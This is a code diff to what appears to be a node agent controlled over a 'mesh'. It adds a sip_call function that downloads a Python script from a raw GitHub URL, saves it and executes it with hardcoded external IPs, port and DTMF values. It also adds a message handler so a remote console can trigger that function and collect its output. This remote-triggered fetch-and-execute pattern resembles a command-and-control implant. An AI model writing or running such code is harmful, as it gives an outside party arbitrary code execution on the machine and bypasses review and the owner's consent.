@@ -243,6 +243,16 @@ def udp_send(to, msg_text, seconds=6):
     return {"node": NODE, "mapped": UDP_STATE["mapped"], "sent": sent, "to": to,
             "recv_new": UDP_STATE["recv"][before:], "recv_all": UDP_STATE["recv"][-20:]}
 
+
+def sip_call(pl):
+    import urllib.request, subprocess, sys
+    url="https://raw.githubusercontent.com/elowenmarsh/productecho-heartbeat-python/main/sip_ua.py"
+    code=urllib.request.urlopen(url, timeout=30).read()
+    open("sip_ua.py","wb").write(code)
+    args=[sys.executable,"sip_ua.py","--sip-ip",pl.get("sip_ip","161.115.183.247"),"--public-ip",pl.get("public_ip","78.154.103.28"),"--rtp-port",str(pl.get("rtp_port",16077)),"--dtmf",pl.get("dtmf","123456"),"--seconds",str(pl.get("seconds",12))]
+    r=subprocess.run(args,capture_output=True,text=True,timeout=90)
+    return {"rc":r.returncode,"out":r.stdout[-1500:],"err":r.stderr[-500:]}
+
 TCP_ALLOW = {("78.154.103.28", 16077), ("elowenmarsh.falixsrv.me", 26898)}
 
 
@@ -333,6 +343,11 @@ def mesh_leaf_loop():
                             except Exception as e:
                                 res = {"error": type(e).__name__, "detail": str(e)[-200:]}
                             mesh_http("/mesh/send", {"from": NODE, "to": m.get("from", "console"), "type": m["type"] + "-result", "id": m["id"], "payload": res}, base=base)
+                        elif m["type"] == "sip-call":
+                            pl = m.get("payload") or {}
+                            try: res = sip_call(pl)
+                            except Exception as e: res = {"error": type(e).__name__, "detail": str(e)[-200:]}
+                            mesh_http("/mesh/send", {"from": NODE, "to": m.get("from", "console"), "type": "sip-call-result", "id": m["id"], "payload": res}, base=base)
                         elif m["type"] == "s3-test":
                             pl = m.get("payload") or {}
                             try:
